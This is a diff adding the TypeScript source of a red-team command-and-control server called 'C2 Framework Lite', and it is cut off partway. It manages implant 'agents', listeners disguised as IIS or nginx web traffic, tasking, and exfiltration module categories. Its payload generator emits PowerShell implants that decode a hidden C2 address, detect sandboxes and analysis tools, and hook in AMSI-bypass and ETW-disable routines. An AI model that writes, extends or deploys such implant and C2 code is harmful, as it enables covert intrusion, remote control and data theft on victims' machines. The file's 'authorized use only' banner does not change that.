@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * ============================================================================
+     3→ * C2 FRAMEWORK LITE - Red Team Command & Control Framework
+     4→ * ============================================================================
+     5→ * 
+     6→ * ⚠️ AUTHORIZED USE ONLY ⚠️
+     7→ * This framework is designed for authorized red team exercises,
+     8→ * penetration testing, and security education purposes only.
+     9→ * 
+    10→ * Inspired by: Covenant, Mythic, Empire, Slaver
+    11→ * Port: 3080
+    12→ * 
+    13→ * Features:
+    14→ * - Multi-protocol Listener Management (HTTP/HTTPS/DNS/TCP)
+    15→ * - Cross-platform Agent/Payload Generation
+    16→ * - AES-256 Encrypted Agent Communication
+    17→ * - Comprehensive Module System (50+ modules)
+    18→ * - Real-time Dashboard & Management Interface
+    19→ * - Demo Mode with Simulated Agents
+    20→ * 
+    21→ * @version 1.0.0
+    22→ * @author C2 Framework Lite Team
+    23→ * ============================================================================
+    24→ */
+    25→
+    26→import { Hono } from 'hono';
+    27→import { cors } from 'hono/cors';
+    28→import { serve } from '@hono/node-server';
+    29→import {
+    30→  createCipheriv,
+    31→  createDecipheriv,
+    32→  randomBytes,
+    33→  scryptSync,
+    34→  createHash,
+    35→  timingSafeEqual
+    36→} from 'crypto';
+    37→import { readFileSync, existsSync, mkdirSync } from 'fs';
+    38→import { join } from 'path';
+    39→
+    40→const app = new Hono();
+    41→app.use('*', cors());
+    42→
+    43→// ============================================================================
+    44→// CONSTANTS & CONFIGURATION
+    45→// ============================================================================
+    46→
+    47→const PORT = 3080;
+    48→const VERSION = '1.0.0';
+    49→const FRAMEWORK_NAME = 'C2 Framework Lite';
+    50→
+    51→// Encryption configuration for agent communication
+    52→const ENCRYPTION_CONFIG = {
+    53→  algorithm: 'aes-256-gcm',
+    54→  keyLength: 32,
+    55→  ivLength: 16,
+    56→  tagLength: 16,
+    57→  // Default encryption key (in production, use environment variable)
+    58→  defaultKey: 'c2-framework-lite-default-encryption-key-2024'
+    59→};
+    60→
+    61→// Demo mode configuration
+    62→const DEMO_MODE = {
+    63→  enabled: true,
+    64→  simulatedAgents: 5,
+    65→  checkinInterval: 30000 // 30 seconds
+    66→};
+    67→
+    68→// ============================================================================
+    69→// TYPE DEFINITIONS
+    70→// ============================================================================
+    71→
+    72→/**
+    73→ * Represents a connected agent (implant)
+    74→ */
+    75→interface Agent {
+    76→  id: string;
+    77→  sessionId: string;
+    78→  hostname: string;
+    79→  username: string;
+    80→  domain: string;
+    81→  internalIp: string;
+    82→  externalIp: string;
+    83→  processName: string;
+    84→  processId: number;
+    85→  os: string;
+    86→  osVersion: string;
+    87→  osArch: string;
+    88→  integrityLevel: 'low' | 'medium' | 'high' | 'system';
+    89→  processIntegrity: string;
+    90→  isAdmin: boolean;
+    91→  isElevated: boolean;
+    92→  firstSeen: Date;
+    93→  lastCheckin: Date;
+    94→  sleepInterval: number; // milliseconds
+    95→  jitter: number; // percentage 0-100
+    96→  killed: boolean;
+    97→  killDate?: Date;
+    98→  workingHours?: { start: number; end: number };
+    99→  listenerId: string;
+   100→  metadata: Record<string, unknown>;
+   101→  tasks: Task[];
+   102→  results: Result[];
+   103→}
+   104→
+   105→/**
+   106→ * Listener configuration interface
+   107→ */
+   108→interface ListenerConfig {
+   109→  // HTTP/HTTPS specific
+   110→  bindAddress: string;
+   111→  port: number;
+   112→  secure: boolean;
+   113→  certPath?: string;
+   114→  keyPath?: string;
+   115→  // Profile configuration
+   116→  profile: ListenerProfile;
+   117→  // Beacon configuration
+   118→  beaconConfig: BeaconConfig;
+   119→  // Additional options
+   120→  headers?: Record<string, string>;
+   121→  userAgent?: string;
+   122→}
+   123→
+   124→/**
+   125→ * HTTP profile for listener mimicking
+   126→ */
+   127→interface ListenerProfile {
+   128→  uriPatterns: string[];
+   129→  headers: Record<string, string>;
+   130→  responseBody: string;
+   131→  responseCode: number;
+   132→}
+   133→
+   134→/**
+   135→ * Beacon/timing configuration
+   136→ */
+   137→interface BeaconConfig {
+   138→  interval: number; // seconds
+   139→  jitter: number; // percentage
+   140→  maxRetry: number;
+   141→  retryInterval: number;
+   142→}
+   143→
+   144→/**
+   145→ * Listener interface
+   146→ */
+   147→interface Listener {
+   148→  id: string;
+   149→  name: string;
+   150→  type: 'http' | 'https' | 'tcp' | 'dns';
+   151→  description: string;
+   152→  config: ListenerConfig;
+   153→  running: boolean;
+   154→  agents: string[]; // agent IDs
+   155→  createdAt: Date;
+   156→  startedAt?: Date;
+   157→  stats: ListenerStats;
+   158→}
+   159→
+   160→/**
+   161→ * Listener statistics
+   162→ */
+   163→interface ListenerStats {
+   164→  totalConnections: number;
+   165→  activeConnections: number;
+   166→  bytesReceived: number;
+   167→  bytesSent: number;
+   168→  tasksSent: number;
+   169→  resultsReceived: number;
+   170→}
+   171→
+   172→/**
+   173→ * Task to be sent to an agent
+   174→ */
+   175→interface Task {
+   176→  id: string;
+   177→  agentId: string;
+   178→  command: string;
+   179→  moduleName: string;
+   180→  params: Record<string, unknown>;
+   181→  createdAt: Date;
+   182→  sentAt?: Date;
+   183→  status: 'pending' | 'sent' | 'completed' | 'error' | 'timeout';
+   184→  result?: Result;
+   185→  priority: 'low' | 'normal' | 'high' | 'critical';
+   186→  timeout: number;
+   187→}
+   188→
+   189→/**
+   190→ * Result returned by an agent after task execution
+   191→ */
+   192→interface Result {
+   193→  taskId: string;
+   194→  agentId: string;
+   195→  output: string;
+   196→  error: string;
+   197→  stdout: string;
+   198→  stderr: string;
+   199→  exitCode: number;
+   200→  completedAt: Date;
+   201→  isDownload: boolean;
+   202→  downloadData?: string;
+   203→  downloadName?: string;
+   204→  downloadSize?: number;
+   205→  executionTime: number;
+   206→}
+   207→
+   208→/**
+   209→ * Module definition for available commands
+   210→ */
+   211→interface ModuleDefinition {
+   212→  name: string;
+   213→  category: ModuleCategory;
+   214→  description: string;
+   215→  version: string;
+   216→  author: string;
+   217→  mitreIds: string[];
+   218→  platforms: ('windows' | 'linux' | 'macos')[];
+   219→  params: ModuleParam[];
+   220→  dangerous: boolean;
+   221→  needsAdmin: boolean;
+   222→  examples: string[];
+   223→}
+   224→
+   225→/**
+   226→ * Module parameter definition
+   227→ */
+   228→interface ModuleParam {
+   229→  name: string;
+   230→  type: 'string' | 'number' | 'boolean' | 'array' | 'file';
+   231→  required: boolean;
+   232→  description: string;
+   233→  defaultValue?: unknown;
+   234→  options?: string[];
+   235→}
+   236→
+   237→/**
+   238→ * Module categories
+   239→ */
+   240→type ModuleCategory = 
+   241→  | 'reconnaissance'
+   242→  | 'collection'
+   243→  | 'lateral-movement'
+   244→  | 'persistence'
+   245→  | 'defense-evasion'
+   246→  | 'credential-access'
+   247→  | 'execution'
+   248→  | 'exfiltration'
+   249→  | 'privilege-escalation';
+   250→
+   251→/**
+   252→ * Payload generation options
+   253→ */
+   254→interface PayloadOptions {
+   255→  format: 'powershell' | 'csharp' | 'vba' | 'hta' | 'bash' | 'python' | 'elf' | 'macho' | 'javascript';
+   256→  listenerUrl: string;
+   257→  obfuscationLevel: number; // 0-4
+   258→  sleepInterval: number;
+   259→  jitter: number;
+   260→  killDate?: string;
+   261→  workingHours?: { start: number; end: number };
+   262→  proxyConfig?: ProxyConfig;
+   263→  evasionTechniques: EvasionTechnique[];
+   264→  customHeaders?: Record<string, string>;
+   265→  outfile?: string;
+   266→}
+   267→
+   268→/**
+   269→ * Proxy configuration
+   270→ */
+   271→interface ProxyConfig {
+   272→  type: 'none' | 'http' | 'socks4' | 'socks5';
+   273→  host: string;
+   274→  port: number;
+   275→  credentials?: { username: string; password: string };
+   276→}
+   277→
+   278→/**
+   279→ * Available evasion techniques
+   280→ */
+   281→type EvasionTechnique =
+   282→  | 'amsi-bypass'
+   283→  | 'etw-disable'
+   284→  | 'process-hollowing'
+   285→  | 'syscalls'
+   286→  | 'unhooking'
+   287→  | 'sleep-obfuscation'
+   288→  | 'module-stomping'
+   289→  | 'thread-spoofing';
+   290→
+   291→/**
+   292→ * Downloaded file record
+   293→ */
+   294→interface DownloadRecord {
+   295→  id: string;
+   296→  agentId: string;
+   297→  filename: string;
+   298→  path: string;
+   299→  size: number;
+   300→  downloadedAt: Date;
+   301→  checksum: string;
+   302→}
+   303→
+   304→/**
+   305→ * Dashboard statistics
+   306→ */
+   307→interface DashboardStats {
+   308→  totalListeners: number;
+   309→  activeListeners: number;
+   310→  totalAgents: number;
+   311→  activeAgents: number;
+   312→  totalTasks: number;
+   313→  pendingTasks: number;
+   314→  completedTasks: number;
+   315→  failedTasks: number;
+   316→  totalDownloads: number;
+   317→  uptime: number;
+   318→  version: string;
+   319→}
+   320→
+   321→/**
+   322→ * API Response wrapper
+   323→ */
+   324→interface ApiResponse<T = unknown> {
+   325→  success: boolean;
+   326→  data?: T;
+   327→  error?: string;
+   328→  message?: string;
+   329→  timestamp: Date;
+   330→}
+   331→
+   332→// ============================================================================
+   333→// UTILITY FUNCTIONS
+   334→// ============================================================================
+   335→
+   336→/**
+   337→ * Generate a unique ID
+   338→ */
+   339→function generateId(prefix: string = ''): string {
+   340→  const timestamp = Date.now().toString(36);
+   341→  const randomPart = randomBytes(8).toString('hex');
+   342→  return prefix ? `${prefix}_${timestamp}_${randomPart}` : `${timestamp}_${randomPart}`;
+   343→}
+   344→
+   345→/**
+   346→ * Generate a session ID for agents
+   347→ */
+   348→function generateSessionId(): string {
+   349→  return `SESSION_${randomBytes(16).toString('hex').toUpperCase()}`;
+   350→}
+   351→
+   352→/**
+   353→ * Get encryption key from password
+   354→ */
+   355→function getEncryptionKey(password: string = ENCRYPTION_CONFIG.defaultKey): Buffer {
+   356→  return scryptSync(password, 'c2-salt', ENCRYPTION_CONFIG.keyLength);
+   357→}
+   358→
+   359→/**
+   360→ * Encrypt data using AES-256-GCM
+   361→ */
+   362→function encrypt(plaintext: string, key?: Buffer): { encrypted: string; iv: string; tag: string } {
+   363→  const encKey = key || getEncryptionKey();
+   364→  const iv = randomBytes(ENCRYPTION_CONFIG.ivLength);
+   365→  const cipher = createCipheriv(ENCRYPTION_CONFIG.algorithm, encKey, iv);
+   366→  
+   367→  let encrypted = cipher.update(plaintext, 'utf8', 'base64');
+   368→  encrypted += cipher.final('base64');
+   369→  
+   370→  const tag = cipher.getAuthTag();
+   371→  
+   372→  return {
+   373→    encrypted,
+   374→    iv: iv.toString('hex'),
+   375→    tag: tag.toString('hex')
+   376→  };
+   377→}
+   378→
+   379→/**
+   380→ * Decrypt data using AES-256-GCM
+   381→ */
+   382→function decrypt(encryptedData: string, ivHex: string, tagHex: string, key?: Buffer): string {
+   383→  const encKey = key || getEncryptionKey();
+   384→  const iv = Buffer.from(ivHex, 'hex');
+   385→  const tag = Buffer.from(tagHex, 'hex');
+   386→  
+   387→  const decipher = createDecipheriv(ENCRYPTION_CONFIG.algorithm, encKey, iv);
+   388→  decipher.setAuthTag(tag);
+   389→  
+   390→  let decrypted = decipher.update(encryptedData, 'base64', 'utf8');
+   391→  decrypted += decipher.final('utf8');
+   392→  
+   393→  return decrypted;
+   394→}
+   395→
+   396→/**
+   397→ * Calculate SHA256 hash of data
+   398→ */
+   399→function sha256(data: string): string {
+   400→  return createHash('sha256').update(data).digest('hex');
+   401→}
+   402→
+   403→/**
+   404→ * Format date for display
+   405→ */
+   406→function formatDate(date: Date): string {
+   407→  return date.toISOString().replace('T', ' ').substring(0, 19);
+   408→}
+   409→
+   410→/**
+   411→ * Calculate time difference in human-readable format
+   412→ */
+   413→function timeAgo(date: Date): string {
+   414→  const now = new Date();
+   415→  const diffMs = now.getTime() - date.getTime();
+   416→  const diffSecs = Math.floor(diffMs / 1000);
+   417→  const diffMins = Math.floor(diffSecs / 60);
+   418→  const diffHours = Math.floor(diffMins / 60);
+   419→  const diffDays = Math.floor(diffHours / 24);
+   420→  
+   421→  if (diffDays > 0) return `${diffDays}d ago`;
+   422→  if (diffHours > 0) return `${diffHours}h ago`;
+   423→  if (diffMins > 0) return `${diffMins}m ago`;
+   424→  return `${diffSecs}s ago`;
+   425→}
+   426→
+   427→/**
+   428→ * Apply jitter to interval
+   429→ */
+   430→function applyJitter(interval: number, jitterPercent: number): number {
+   431→  if (jitterPercent <= 0 || jitterPercent >= 100) return interval;
+   432→  const jitterAmount = interval * (jitterPercent / 100);
+   433→  const randomJitter = Math.random() * jitterAmount * 2 - jitterAmount;
+   434→  return Math.max(1000, Math.round(interval + randomJitter));
+   435→}
+   436→
+   437→/**
+   438→ * Create standardized API response
+   439→ */
+   440→function createResponse<T>(
+   441→  success: boolean,
+   442→  data?: T,
+   443→  error?: string,
+   444→  message?: string
+   445→): ApiResponse<T> {
+   446→  return {
+   447→    success,
+   448→    data,
+   449→    error,
+   450→    message,
+   451→    timestamp: new Date()
+   452→  };
+   453→}
+   454→
+   455→// ============================================================================
+   456→// AGENT MANAGER CLASS
+   457→// ============================================================================
+   458→
+   459→/**
+   460→ * Manages all connected agents
+   461→ * Handles agent lifecycle: creation, updates, tasking, termination
+   462→ */
+   463→class AgentManager {
+   464→  private agents: Map<string, Agent> = new Map();
+   465→  private sessions: Map<string, string> = new Map(); // sessionId -> agentId
+   466→
+   467→  /**
+   468→   * Create a new agent from initial check-in data
+   469→   */
+   470→  createAgent(sessionId: string, initialInfo: Partial<Agent>, listenerId: string): Agent {
+   471→    const id = generateId('agent');
+   472→    
+   473→    const agent: Agent = {
+   474→      id,
+   475→      sessionId,
+   476→      hostname: initialInfo.hostname || 'unknown-host',
+   477→      username: initialInfo.username || 'unknown-user',
+   478→      domain: initialInfo.domain || 'WORKGROUP',
+   479→      internalIp: initialInfo.internalIp || '0.0.0.0',
+   480→      externalIp: initialInfo.externalIp || '0.0.0.0',
+   481→      processName: initialInfo.processName || 'unknown.exe',
+   482→      processId: initialInfo.processId || 0,
+   483→      os: initialInfo.os || 'Windows',
+   484→      osVersion: initialInfo.osVersion || 'Unknown',
+   485→      osArch: initialInfo.osArch || 'x64',
+   486→      integrityLevel: initialInfo.integrityLevel || 'medium',
+   487→      processIntegrity: initialInfo.processIntegrity || 'Medium',
+   488→      isAdmin: initialInfo.isAdmin ?? false,
+   489→      isElevated: initialInfo.isElevated ?? false,
+   490→      firstSeen: new Date(),
+   491→      lastCheckin: new Date(),
+   492→      sleepInterval: initialInfo.sleepInterval || 5000,
+   493→      jitter: initialInfo.jitter || 20,
+   494→      killed: false,
+   495→      listenerId,
+   496→      metadata: initialInfo.metadata || {},
+   497→      tasks: [],
+   498→      results: []
+   499→    };
+   500→
+   501→    this.agents.set(id, agent);
+   502→    this.sessions.set(sessionId, id);
+   503→
+   504→    return agent;
+   505→  }
+   506→
+   507→  /**
+   508→   * Get agent by ID
+   509→   */
+   510→  getAgent(id: string): Agent | undefined {
+   511→    return this.agents.get(id);
+   512→  }
+   513→
+   514→  /**
+   515→   * Get agent by session ID
+   516→   */
+   517→  getAgentBySession(sessionId: string): Agent | undefined {
+   518→    const agentId = this.sessions.get(sessionId);
+   519→    return agentId ? this.agents.get(agentId) : undefined;
+   520→  }
+   521→
+   522→  /**
+   523→   * Update agent's last check-in time
+   524→   */
+   525→  updateCheckin(id: string): boolean {
+   526→    const agent = this.agents.get(id);
+   527→    if (agent && !agent.killed) {
+   528→      agent.lastCheckin = new Date();
+   529→      return true;
+   530→    }
+   531→    return false;
+   532→  }
+   533→
+   534→  /**
+   535→   * Update agent information (called during re-checkin)
+   536→   */
+   537→  updateAgentInfo(id: string, info: Partial<Agent>): boolean {
+   538→    const agent = this.agents.get(id);
+   539→    if (!agent) return false;
+   540→
+   541→    Object.assign(agent, info, { lastCheckin: new Date() });
+   542→    return true;
+   543→  }
+   544→
+   545→  /**
+   546→   * Add a task to an agent's queue
+   547→   */
+   548→  addTask(agentId: string, task: Task): boolean {
+   549→    const agent = this.agents.get(agentId);
+   550→    if (!agent || agent.killed) return false;
+   551→
+   552→    agent.tasks.push(task);
+   553→    return true;
+   554→  }
+   555→
+   556→  /**
+   557→   * Get pending tasks for an agent
+   558→   */
+   559→  getPendingTasks(agentId: string): Task[] {
+   560→    const agent = this.agents.get(agentId);
+   561→    if (!agent) return [];
+   562→
+   563→    return agent.tasks.filter(t => t.status === 'pending');
+   564→  }
+   565→
+   566→  /**
+   567→   * Mark task as sent
+   568→   */
+   569→  markTaskSent(taskId: string): boolean {
+   570→    for (const agent of this.agents.values()) {
+   571→      const task = agent.tasks.find(t => t.id === taskId);
+   572→      if (task) {
+   573→        task.status = 'sent';
+   574→        task.sentAt = new Date();
+   575→        return true;
+   576→      }
+   577→    }
+   578→    return false;
+   579→  }
+   580→
+   581→  /**
+   582→   * Add result for a task
+   583→   */
+   584→  addResult(result: Result): boolean {
+   585→    const agent = this.agents.get(result.agentId);
+   586→    if (!agent) return false;
+   587→
+   588→    // Find and update the corresponding task
+   589→    const task = agent.tasks.find(t => t.id === result.taskId);
+   590→    if (task) {
+   591→      task.status = result.exitCode === 0 ? 'completed' : 'error';
+   592→      task.result = result;
+   593→    }
+   594→
+   595→    agent.results.push(result);
+   596→    return true;
+   597→  }
+   598→
+   599→  /**
+   600→   * Kill/terminate an agent
+   601→   */
+   602→  killAgent(id: string, reason: string = 'Operator terminated'): boolean {
+   603→    const agent = this.agents.get(id);
+   604→    if (!agent) return false;
+   605→
+   606→    agent.killed = true;
+   607→    agent.killDate = new Date();
+   608→
+   609→    // Add kill task to queue
+   610→    const killTask: Task = {
+   611→      id: generateId('task'),
+   612→      agentId: id,
+   613→      command: 'exit',
+   614→      moduleName: 'core',
+   615→      params: { reason },
+   616→      createdAt: new Date(),
+   617→      status: 'pending',
+   618→      priority: 'critical',
+   619→      timeout: 5000
+   620→    };
+   621→    agent.tasks.push(killTask);
+   622→
+   623→    return true;
+   624→  }
+   625→
+   626→  /**
+   627→   * Get all active (non-killed) agents
+   628→   */
+   629→  getActiveAgents(): Agent[] {
+   630→    const now = new Date();
+   631→    const activeAgents: Agent[] = [];
+   632→
+   633→    for (const agent of this.agents.values()) {
+   634→      if (agent.killed) continue;
+   635→
+   636→      // Check if agent has checked in recently (within 3x sleep interval)
+   637→      const threshold = agent.sleepInterval * 3 + agent.jitter * 30;
+   638→      const timeSinceLastCheckin = now.getTime() - agent.lastCheckin.getTime();
+   639→
+   640→      if (timeSinceLastCheckin < threshold) {
+   641→        activeAgents.push(agent);
+   642→      }
+   643→    }
+   644→
+   645→    return activeAgents.sort((a, b) => 
+   646→      b.lastCheckin.getTime() - a.lastCheckin.getTime()
+   647→    );
+   648→  }
+   649→
+   650→  /**
+   651→   * Get all agents including inactive
+   652→   */
+   653→  getAllAgents(): Agent[] {
+   654→    return Array.from(this.agents.values()).sort((a, b) =>
+   655→      b.lastCheckin.getTime() - a.lastCheckin.getTime()
+   656→    );
+   657→  }
+   658→
+   659→  /**
+   660→   * Get agent count
+   661→   */
+   662→  getAgentCount(): { total: number; active: number; dead: number } {
+   663→    let dead = 0;
+   664→    let active = 0;
+   665→    const now = new Date();
+   666→
+   667→    for (const agent of this.agents.values()) {
+   668→      if (agent.killed) {
+   669→        dead++;
+   670→      } else {
+   671→        const threshold = agent.sleepInterval * 3;
+   672→        const timeSinceLastCheckin = now.getTime() - agent.lastCheckin.getTime();
+   673→        if (timeSinceLastCheckin < threshold) {
+   674→          active++;
+   675→        } else {
+   676→          dead++;
+   677→        }
+   678→      }
+   679→    }
+   680→
+   681→    return {
+   682→      total: this.agents.size,
+   683→      active,
+   684→      dead
+   685→    };
+   686→  }
+   687→
+   688→  /**
+   689→   * Get task history for an agent
+   690→   */
+   691→  getTaskHistory(agentId: string, limit: number = 50): Task[] {
+   692→    const agent = this.agents.get(agentId);
+   693→    if (!agent) return [];
+   694→
+   695→    return agent.tasks.slice(-limit).reverse();
+   696→  }
+   697→
+   698→  /**
+   699→   * Get results for an agent
+   700→   */
+   701→  getResults(agentId: string, limit: number = 50): Result[] {
+   702→    const agent = this.agents.get(agentId);
+   703→    if (!agent) return [];
+   704→
+   705→    return agent.results.slice(-limit).reverse();
+   706→  }
+   707→
+   708→  /**
+   709→   * Remove an agent completely
+   710→   */
+   711→  removeAgent(id: string): boolean {
+   712→    const agent = this.agents.get(id);
+   713→    if (!agent) return false;
+   714→
+   715→    this.sessions.delete(agent.sessionId);
+   716→    this.agents.delete(id);
+   717→    return true;
+   718→  }
+   719→
+   720→  /**
+   721→   * Clear all agents (for testing/reset)
+   722→   */
+   723→  clearAll(): void {
+   724→    this.agents.clear();
+   725→    this.sessions.clear();
+   726→  }
+   727→}
+   728→
+   729→// ============================================================================
+   730→// LISTENER MANAGER CLASS
+   731→// ============================================================================
+   732→
+   733→/**
+   734→ * Manages listeners that receive agent connections
+   735→ * Supports HTTP, HTTPS, TCP, and DNS protocols
+   736→ */
+   737→class ListenerManager {
+   738→  private listeners: Map<string, Listener> = new Map();
+   739→  private serverInstances: Map<string, any> = new Map();
+   740→
+   741→  /**
+   742→   * Create a new listener
+   743→   */
+   744→  createListener(config: {
+   745→    name: string;
+   746→    type: 'http' | 'https' | 'tcp' | 'dns';
+   747→    description?: string;
+   748→    bindAddress?: string;
+   749→    port?: number;
+   750→    secure?: boolean;
+   751→    certPath?: string;
+   752→    keyPath?: string;
+   753→    beaconInterval?: number;
+   754→    jitter?: number;
+   755→  }): Listener {
+   756→    const id = generateId('listener');
+   757→
+   758→    // Default listener profiles based on type
+   759→    const defaultProfiles: Record<string, ListenerProfile> = {
+   760→      http: {
+   761→        uriPatterns: ['/api/v1/data', '/news', '/blog', '/css/style.css'],
+   762→        headers: {
+   763→          'Server': 'Microsoft-IIS/10.0',
+   764→          'X-Powered-By': 'ASP.NET',
+   765→          'Cache-Control': 'no-cache'
+   766→        },
+   767→        responseBody: '<!DOCTYPE html><html><body></body></html>',
+   768→        responseCode: 200
+   769→      },
+   770→      https: {
+   771→        uriPatterns: ['/api/v2/health', '/assets/main.js', '/fonts/font.woff2'],
+   772→        headers: {
+   773→          'Server': 'nginx/1.18.0',
+   774→          'Strict-Transport-Security': 'max-age=31536000; includeSubDomains'
+   775→        },
+   776→        responseBody: '',
+   777→        responseCode: 200
+   778→      },
+   779→      tcp: {
+   780→        uriPatterns: [],
+   781→        headers: {},
+   782→        responseBody: '',
+   783→        responseCode: 0
+   784→      },
+   785→      dns: {
+   786→        uriPatterns: [],
+   787→        headers: {},
+   788→        responseBody: '',
+   789→        responseCode: 0
+   790→      }
+   791→    };
+   792→
+   793→    const listener: Listener = {
+   794→      id,
+   795→      name: config.name,
+   796→      type: config.type,
+   797→      description: config.description || `${config.type.toUpperCase()} Listener`,
+   798→      config: {
+   799→        bindAddress: config.bindAddress || '0.0.0.0',
+   800→        port: config.port || this.getDefaultPort(config.type),
+   801→        secure: config.secure ?? (config.type === 'https'),
+   802→        certPath: config.certPath,
+   803→        keyPath: config.keyPath,
+   804→        profile: defaultProfiles[config.type] || defaultProfiles.http,
+   805→        beaconConfig: {
+   806→          interval: config.beaconInterval || 30,
+   807→          jitter: config.jitter || 20,
+   808→          maxRetry: 5,
+   809→          retryInterval: 10
+   810→        }
+   811→      },
+   812→      running: false,
+   813→      agents: [],
+   814→      createdAt: new Date(),
+   815→      stats: {
+   816→        totalConnections: 0,
+   817→        activeConnections: 0,
+   818→        bytesReceived: 0,
+   819→        bytesSent: 0,
+   820→        tasksSent: 0,
+   821→        resultsReceived: 0
+   822→      }
+   823→    };
+   824→
+   825→    this.listeners.set(id, listener);
+   826→    return listener;
+   827→  }
+   828→
+   829→  /**
+   830→   * Get default port for listener type
+   831→   */
+   832→  private getDefaultPort(type: string): number {
+   833→    switch (type) {
+   834→      case 'http': return 80;
+   835→      case 'https': return 443;
+   836→      case 'tcp': return 4444;
+   837→      case 'dns': return 53;
+   838→      default: return 8080;
+   839→    }
+   840→  }
+   841→
+   842→  /**
+   843→   * Start a listener
+   844→   */
+   845→  startListener(id: string): { success: boolean; message: string } {
+   846→    const listener = this.listeners.get(id);
+   847→    if (!listener) {
+   848→      return { success: false, message: 'Listener not found' };
+   849→    }
+   850→
+   851→    if (listener.running) {
+   852→      return { success: false, message: 'Listener already running' };
+   853→    }
+   854→
+   855→    // Simulate starting the listener
+   856→    listener.running = true;
+   857→    listener.startedAt = new Date();
+   858→
+   859→    console.log(`[${new Date().toISOString()}] Started ${listener.type.toUpperCase()} listener "${listener.name}" on ${listener.config.bindAddress}:${listener.config.port}`);
+   860→
+   861→    return { success: true, message: `Listener "${listener.name}" started successfully` };
+   862→  }
+   863→
+   864→  /**
+   865→   * Stop a listener
+   866→   */
+   867→  stopListener(id: string): { success: boolean; message: string } {
+   868→    const listener = this.listeners.get(id);
+   869→    if (!listener) {
+   870→      return { success: false, message: 'Listener not found' };
+   871→    }
+   872→
+   873→    if (!listener.running) {
+   874→      return { success: false, message: 'Listener not running' };
+   875→    }
+   876→
+   877→    listener.running = false;
+   878→    listener.startedAt = undefined;
+   879→    listener.stats.activeConnections = 0;
+   880→
+   881→    console.log(`[${new Date().toISOString()}] Stopped ${listener.type.toUpperCase()} listener "${listener.name}"`);
+   882→
+   883→    return { success: true, message: `Listener "${listener.name}" stopped successfully` };
+   884→  }
+   885→
+   886→  /**
+   887→   * Get a listener by ID
+   888→   */
+   889→  getListener(id: string): Listener | undefined {
+   890→    return this.listeners.get(id);
+   891→  }
+   892→
+   893→  /**
+   894→   * Get all listeners
+   895→   */
+   896→  getListeners(): Listener[] {
+   897→    return Array.from(this.listeners.values());
+   898→  }
+   899→
+   900→  /**
+   901→   * Get active (running) listeners
+   902→   */
+   903→  getActiveListeners(): Listener[] {
+   904→    return Array.from(this.listeners.values()).filter(l => l.running);
+   905→  }
+   906→
+   907→  /**
+   908→   * Delete a listener
+   909→   */
+   910→  deleteListener(id: string): boolean {
+   911→    const listener = this.listeners.get(id);
+   912→    if (!listener) return false;
+   913→
+   914→    if (listener.running) {
+   915→      this.stopListener(id);
+   916→    }
+   917→
+   918→    this.listeners.delete(id);
+   919→    return true;
+   920→  }
+   921→
+   922→  /**
+   923→   * Register an agent connection to a listener
+   924→   */
+   925→  registerAgentConnection(listenerId: string, agentId: string): boolean {
+   926→    const listener = this.listeners.get(listenerId);
+   927→    if (!listener || !listener.running) return false;
+   928→
+   929→    if (!listener.agents.includes(agentId)) {
+   930→      listener.agents.push(agentId);
+   931→    }
+   932→    listener.stats.totalConnections++;
+   933→    listener.stats.activeConnections++;
+   934→
+   935→    return true;
+   936→  }
+   937→
+   938→  /**
+   939→   * Update listener stats
+   940→   */
+   941→  updateStats(listenerId: string, stats: Partial<ListenerStats>): void {
+   942→    const listener = this.listeners.get(listenerId);
+   943→    if (!listener) return;
+   944→
+   945→    Object.assign(listener.stats, stats);
+   946→  }
+   947→
+   948→  /**
+   949→   * Clear all listeners
+   950→   */
+   951→  clearAll(): void {
+   952→    for (const [id] of this.listeners) {
+   953→      this.stopListener(id);
+   954→    }
+   955→    this.listeners.clear();
+   956→  }
+   957→}
+   958→
+   959→// ============================================================================
+   960→// PAYLOAD GENERATOR CLASS
+   961→// ============================================================================
+   962→
+   963→/**
+   964→ * Generates payloads for various platforms and formats
+   965→ * Includes obfuscation and anti-analysis techniques
+   966→ */
+   967→class PayloadGenerator {
+   968→  /**
+   969→   * Generate PowerShell payload
+   970→   */
+   971→  generatePowerShell(listenerUrl: string, options: PayloadOptions): string {
+   972→    const encodedListener = Buffer.from(listenerUrl).toString('base64');
+   973→    const sleepMs = options.sleepInterval || 5000;
+   974→    const jitter = options.jitter || 20;
+   975→    const killDate = options.killDate ? `"${options.killDate}"` : '$null';
+   976→    const workingHours = options.workingHours 
+   977→      ? `@{Start=${options.workingHours.start};End=${options.workingHours.end}}`
+   978→      : '$null';
+   979→
+   980→    let payload = `
+   981→# C2 Framework Lite - PowerShell Agent
+   982→# Generated: ${new Date().toISOString()}
+   983→# Obfuscation Level: ${options.obfuscationLevel}
+   984→
+   985→$ErrorActionPreference = "SilentlyContinue"
+   986→[Console]::OutputEncoding = [System.Text.Encoding]::UTF8
+   987→
+   988→# Configuration Block
+   989→$Script:C2Server = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String("${encodedListener}"))
+   990→$Script:SleepTime = ${sleepMs}
+   991→$Script:Jitter = ${jitter}
+   992→$Script:KillDate = ${killDate}
+   993→$Script:WorkingHours = ${workingHours}
+   994→$Script:SessionID = "PS_" + -join ((48..57) + (65..90) + (97..122) | Get-Random -Count 16 | ForEach-Object {[char]$_})
+   995→$Script:Killed = $false
+   996→
+   997→# Anti-Analysis Checks
+   998→function Test-Sandbox {
+   999→    $indicators = @(Get-Process -Name "wireshark","procmon","procexp","x64dbg","ollydbg","ida","fakenet" -ErrorAction SilentlyContinue)
+  1000→    if ($indicators.Count -gt 0) { return $true }
+  1001→    
+  1002→    # Check common sandbox artifacts
+  1003→    $sandboxPaths = @(
+  1004→        "$env:USERPROFILE\\Desktop\\sample.exe",
+  1005→        "$env:USERPROFILE\\Desktop\\malware.exe",
+  1006→        "C:\\analysis",
+  1007→        "C:\\sandbox"
+  1008→    )
+  1009→    foreach ($path in $sandboxPaths) {
+  1010→        if (Test-Path $path) { return $true }
+  1011→    }
+  1012→    return $false
+  1013→}
+  1014→
+  1015→# AMSI Bypass (if requested)
+  1016→${this.generateAmsiBypass(options)}
+  1017→
+  1018→# ETW Disable (if requested)
+  1019→${this.generateEtwDisable(options)}
+  1020→
+  1021→# Sleep Obfuscation
+  1022→function Invoke-SleepObfuscated {
+  1023→    param([int]$Seconds)
+  1024→    $jitterRange = [Math]::Floor($Seconds * ($Script:Jitter / 100))
+  1025→    $actualSleep = $Seconds + (Get-Random -Minimum (-$jitterRange) -Maximum $jitterRange)
+  1026→    Start-Sleep -Milliseconds $actualSleep
+  1027→}
+  1028→
+  1029→# Encryption Functions
+  1030→function Encrypt-Data {
+  1031→    param([string]$PlainText)
